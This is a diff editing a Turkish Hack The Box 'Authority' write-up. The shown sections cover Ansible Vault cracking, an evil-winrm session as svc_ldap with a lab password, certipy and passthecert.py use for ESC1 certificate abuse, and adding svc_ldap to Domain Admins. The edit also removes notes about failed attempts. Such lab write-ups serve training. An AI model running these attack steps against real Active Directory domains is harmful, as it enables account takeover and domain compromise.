@@ -1,14 +1,11 @@
 ---
-title: "Hack The Box — Authority Writeup (CRTP Formatlı Pentest Raporu)"
+title: "Hack The Box — Authority Writeup"
 date: "2026-12-04"
 tags: ["Active Directory", "Ansible Vault", "PWM", "LDAP Relay", "AD CS ESC1", "MachineAccountQuota", "PassTheCert", "CRTP"]
 excerpt: "SMB paylaşımında bulunan Ansible otomasyon dosyalarındaki vault-şifreli parolaların kırılması, PWM (Password Self-Service) uygulamasının LDAP test özelliği kötüye kullanılarak Responder ile bir servis hesabının düz metin parolasının relay edilmesi, AD CS üzerinde ESC1 zafiyetinin MachineAccountQuota suistimaliyle istismarı ve PassTheCert ile açılan LDAP Shell üzerinden Domain Admins grup üyeliği kazanılması."
 read: "18 dk"
 ---
 
-> Bu rapor, angajman sırasında toplanan gerçek komut/çıktı loglarından derlenmiştir; hiçbir adım veya payload kısaltılmamış/değiştirilmemiştir.
-
----
 
 ## 1. Executive Summary
 
@@ -280,8 +277,6 @@ Vault password: !@#$%^&*
 Decryption successful
 ```
 
-> İlk denemede `pwm_admin_login.yml` için `Input is not vault encrypted data` hatası alındı — bu, dosyanın bir önceki denemede zaten decrypt edilmiş (düz metne çevrilmiş) olmasından kaynaklanıyordu; `ansible-vault decrypt` zaten-düz-metin bir dosya üzerinde tekrar çalıştırılamaz.
-
 ```bash
 cat pwm_admin_login.yml
 cat pwm_admin_password.yml
@@ -359,8 +354,6 @@ Mode                LastWriteTime         Length Name
 *Evil-WinRM* PS C:\Users\svc_ldap\Desktop> cat user.txt
 8c55996999bfcb4ada2018b95500d702
 ```
-
-> **Not:** `evil-winrm -i 10.129.142.151 ...` ve `-i 10.129.142.172 ...` ile yapılan ilk iki bağlantı denemesi Ctrl+C/Ctrl+Z ile askıya alındı (muhtemelen yanlış IP — `.151` bu ortamda geçersiz bir adres — ve ardından tırnak içinde `!` karakterinin shell tarafından yanlış yorumlanması); `authority.htb` hostname'i ve tam tırnaklı parola (`'lDaP_1n_th3_cle4r!'`) ile yapılan üçüncü deneme başarılı oldu. **Neden:** zsh gibi kabuklarda `!` geçmiş komut genişletmesi (history expansion) tetikleyebilir; parolayı tek tırnak içine almak bunu engeller.
 
 ---
 
@@ -462,28 +455,8 @@ certipy-ad auth -pfx administrator.pfx -username Administrator -domain authority
 
 **Neden bu hata farklı:** `KDC_ERR_PADATA_TYPE_NOSUPP`, clock-skew'den farklı olarak **KDC'nin PKINIT pre-authentication türünü desteklemediğini** gösteriyor — bu ortamda doğrudan sertifika→TGT yolu kapalı. Bu yüzden aynı sertifikayı **Kerberos'a hiç ihtiyaç duymayan** bir protokole, LDAP/Schannel'e yönlendirdik.
 
-**Araç yolu sorunları (saha gerçeği — atlamadan belgeliyoruz):**
-```bash
-python3 /home/kali/PassTheCert/passthecert.py -action ldap-shell -crt administrator.pfx -domain authority.htb -dc-ip 10.129.142.172
-```
-```text
-python3: can't open file '/home/kali/PassTheCert/passthecert.py': [Errno 2] No such file or directory
-```
-GitHub deposu incelendiğinde `PassTheCert/Python/` klasöründe sadece bir `README.md` olduğu, gerçek scriptin ana dizinde (`/home/kali/passthecert.py`) zaten mevcut olduğu görüldü; `PassTheCert/` (C#/Python repo klasörü) karışıklığı giderip silindi:
-```bash
-rm -rf PassTheCert
-```
+Çözüm — `passthecert.py`'nin ayrı `.crt`/`.key` istemesi:**
 
-**Certipy'nin yerleşik `-ldap-shell` özelliği de denendi (dosya yolu hatası nedeniyle başarısız):**
-```bash
-certipy-ad auth -pfx administrator.pfx -username Administrator -domain authority.htb -dc-ip 10.129.142.172 -ldap-shell
-```
-```text
-[-] Failed to load PFX file: [Errno 2] No such file or directory: 'administrator.pfx'
-```
-*(Farklı bir çalışma dizininde çalıştırıldığı için dosya bulunamadı — basit bir path hatası.)*
-
-**Asıl çözüm — `passthecert.py`'nin ayrı `.crt`/`.key` istemesi:**
 ```bash
 python3 passthecert.py -action ldap-shell -crt administrator.pfx -domain authority.htb -dc-ip 10.129.142.172
 ```
@@ -516,16 +489,7 @@ u:HTB\Administrator
 ### 4.10 Bulgu #8 — LDAP Shell Üzerinden Domain Admins Yetki Yükseltmesi
 
 LDAP shell'in desteklediği komutlar sınırlı (gerçek bir OS shell değil, dizin nesnelerini değiştiren özel komutlar):
-```text
-# ls
-*** Unknown syntax: ls
-# dir
-*** Unknown syntax: dir
-# pwd
-*** Unknown syntax: pwd
-```
 
-**Doğru komut — `svc_ldap`'i Domain Admins'e ekle:**
 ```text
 # add_user_to_group svc_ldap "Domain Admins"
 Adding user: svc_ldap to group Domain Admins result: OK
